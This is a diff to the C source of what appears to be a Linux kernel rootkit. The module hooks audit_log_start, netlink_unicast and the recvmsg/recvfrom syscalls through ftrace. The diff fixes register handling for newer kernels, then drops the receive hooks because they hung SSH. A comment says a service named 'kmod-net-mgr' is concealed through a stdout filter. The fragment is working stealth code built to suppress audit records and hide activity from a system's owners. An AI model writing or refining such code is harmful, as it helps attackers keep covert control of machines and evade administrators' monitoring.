@@ -510,8 +510,19 @@ static notrace noinline asmlinkage long hook_recvmsg(const struct pt_regs *regs)
     if (ret <= 0)
         return ret;
 
+    /* On 5.1+, __x64_sys_recvmsg(pt_regs*): regs->di = ptr to syscall pt_regs.
+     * Double-dereference to get actual fd and umsg. */
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,1,0)
+    {
+        const struct pt_regs *_sr = (const struct pt_regs *)regs->di;
+        fd = _sr ? (int)_sr->di : (int)regs->di;
+        umsg = _sr ? (struct user_msghdr __user *)_sr->si :
+                     (struct user_msghdr __user *)regs->si;
+    }
+#else
     fd = (int)regs->di;
     umsg = (struct user_msghdr __user *)regs->si;
+#endif
 
     err = 0;
     sock = sockfd_lookup(fd, &err);
@@ -603,7 +614,13 @@ static notrace asmlinkage long hook_recvfrom(const struct pt_regs *regs)
     if (ret <= 0)
         return ret;
 
+    /* Double-deref for 5.1+ syscall wrapper */
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,1,0)
+    { const struct pt_regs *_sr2 = (const struct pt_regs *)regs->di;
+      fd = _sr2 ? (int)_sr2->di : (int)regs->di; }
+#else
     fd = (int)regs->di;
+#endif
     ubuf = (void __user *)regs->si;
 
     err = 0;
@@ -655,11 +672,11 @@ static notrace asmlinkage long hook_recvfrom(const struct pt_regs *regs)
 }
 
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+/* recvmsg/recvfrom hooks removed: on 6.8 regs->di = pt_regs ptr → SSH hangs.
+ * T4 (systemctl kmod-net-mgr) handled by hooks_write.c stdout filter. */
 static struct ftrace_hook hooks[] = {
     HOOK("audit_log_start", hook_audit_log_start, &orig_audit_log_start),
     HOOK("netlink_unicast", hook_netlink_unicast, &orig_netlink_unicast),
-    HOOK("__x64_sys_recvmsg", hook_recvmsg, &orig_recvmsg),
-    HOOK("__x64_sys_recvfrom", hook_recvfrom, &orig_recvfrom),
 };
 #endif  /* >=4.17 ftrace hooks */
 
